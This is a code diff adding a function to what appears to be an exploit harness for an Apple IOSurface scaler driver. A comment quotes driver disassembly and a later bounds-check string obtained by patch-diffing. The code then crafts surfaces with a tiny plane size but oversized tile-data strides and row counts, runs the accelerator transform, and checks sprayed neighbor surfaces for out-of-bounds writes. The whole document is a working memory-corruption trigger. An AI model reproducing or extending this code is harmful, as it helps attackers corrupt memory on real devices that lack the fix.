@@ -1474,3 +1474,115 @@ int run_scaler_overflow(int phase) {
     CFRelease(acc);
     return hits;
 }
+
+// ---------------------------------------------------------------------------
+// run_scaler_tile_extent — the one construct the 27.3 strings point at.
+//
+// 27.0.1 MSR25::adjustBufferPhysicalAddresses (0xfffffff008d0499c):
+//     mul  x21, x25, x21     ; pitch * macroblock_rows
+//     ldr  x8,  [x27]
+//     add  x8,  x8, x21      ; physical address += that product
+//     str  x8,  [x27]
+// with no compare between mul and add.
+//
+// 27.3 adds exactly that compare, and names the two quantities it compares:
+//     "Plane %u tiled write extent %llu exceeds plane tile-data size %llu
+//      (stride %llu x %llu macroblock rows)"
+//
+// So the surface needs a *small* PlaneSize and a huge BytesPerRowOfTileData,
+// with HeightInCompressedTiles rows. IOSurfaceCreate checks plane size against
+// alloc, but nothing there checks stride x rows, which is why the driver had to
+// start checking it.
+// ---------------------------------------------------------------------------
+
+int run_scaler_tile_extent(void) {
+    if (!load_iosurface() || !load_accelerator()) return -1;
+
+    IOSurfaceAcceleratorRef acc = NULL;
+    IOReturn kr = gCreate(kCFAllocatorDefault, NULL, &acc);
+    if (kr != kIOReturnSuccess || !acc) {
+        log_both("tileext: accelerator create fail kr=0x%x", kr);
+        return -1;
+    }
+
+    IOSurfaceRef src = make_surface(64, 32, 'BGRA', 64 * 32 * 4, nil, nil);
+    if (!src) { log_both("tileext: src fail"); CFRelease(acc); return -1; }
+    fill_surface_pattern(src, 0xABABABABu, 64 * 32 * 4);
+
+    IOSurfaceRef nb[ALIAS_NEIGHBORS] = { NULL };
+    for (int i = 0; i < ALIAS_NEIGHBORS; i++) {
+        nb[i] = make_surface(ALIAS_DIM, ALIAS_DIM, 'BGRA', ALIAS_BYTES, nil, nil);
+        if (!nb[i]) break;
+        uint32_t warm = 0;
+        uint8_t wr[72];
+        alias_fill_rect(wr, 0, 64, 32, 64, 32);
+        (void)call_transform(acc, src, nb[i], wr, &warm);
+    }
+
+    const uint32_t alloc = 0x8000;            // 32 KiB of real backing
+    const uint64_t strides[] = { 0x100, 0x1000, 0x4000, 0x10000, 0x40000, 0x100000 };
+    int hits = 0;
+
+    for (size_t si = 0; si < sizeof(strides) / sizeof(strides[0]); si++) {
+        uint64_t stride = strides[si];
+        @autoreleasepool {
+            for (int i = 0; i < ALIAS_NEIGHBORS; i++)
+                if (nb[i]) fill_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i, ALIAS_BYTES);
+
+            NSDictionary *plane = @{
+                @"IOSurfacePlaneWidth": @64,
+                @"IOSurfacePlaneHeight": @32,
+                @"IOSurfacePlaneBytesPerRow": @0x100,
+                @"IOSurfacePlaneOffset": @0,
+                @"IOSurfacePlaneSize": @(alloc),
+                @"IOSurfacePlaneCompressedTileDataRegionOffset": @0,
+                @"IOSurfacePlaneCompressedTileHeaderRegionOffset": @0x4000,
+                @"IOSurfacePlaneBytesPerRowOfTileData": @(stride),
+                @"IOSurfacePlaneBytesPerTileData": @(stride),
+                @"IOSurfacePlaneCompressedTileWidth": @16,
+                @"IOSurfacePlaneCompressedTileHeight": @16,
+                @"IOSurfacePlaneWidthInCompressedTiles": @4,
+                @"IOSurfacePlaneHeightInCompressedTiles": @(uint32_t)(stride / 0x100),
+                @"IOSurfacePlaneCompressionType": @"kIOSurfaceCompressionTypeInterchange",
+            };
+            IOSurfaceRef dst = make_surface(64, 32, 'BGRA', alloc,
+                @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatInterchangeTiled",
+                   @"IOSurfaceCompressionType": @"kIOSurfaceCompressionTypeInterchange" },
+                @[ plane ]);
+            if (!dst) {
+                log_both("tileext: stride=0x%llx surface rejected at create", stride);
+                continue;
+            }
+
+            uint32_t cmd = 0;
+            uint8_t rect[72];
+            alias_fill_rect(rect, 0, 64, 32, 64, 32);
+            mark_case("tileext", "interchange-tiled", (int64_t)stride, alloc, 0x100, 32);
+            IOReturn r = call_transform(acc, src, dst, rect, &cmd);
+            log_both("tileext: stride=0x%llx rows=%llu extent=%llu plane=%u -> kr=0x%x",
+                     stride, (unsigned long long)(stride / 0x100),
+                     (unsigned long long)(stride / 0x100 * 0x100), alloc, r);
+
+            for (int i = 0; i < ALIAS_NEIGHBORS; i++) {
+                if (!nb[i]) continue;
+                size_t off = 0; uint32_t val = 0;
+                if (alias_first_mismatch(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i,
+                                         ALIAS_BYTES, &off, &val)) {
+                    int changed = scan_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i,
+                                                       ALIAS_BYTES, &off);
+                    log_both("tileext HIT stride=0x%llx nb=%d off=0x%zx val=0x%08x words=%d",
+                             stride, i, off, val, changed);
+                    alias_write_hit(0, (uint32_t)(stride / 0x100), 0x100, alloc, i, off, val, changed);
+                    hits++;
+                }
+            }
+            CFRelease(dst);
+        }
+    }
+
+    log_both("tileext: done hits=%d", hits);
+    for (int i = 0; i < ALIAS_NEIGHBORS; i++) if (nb[i]) CFRelease(nb[i]);
+    CFRelease(src);
+    CFRelease(acc);
+    return hits;
+}
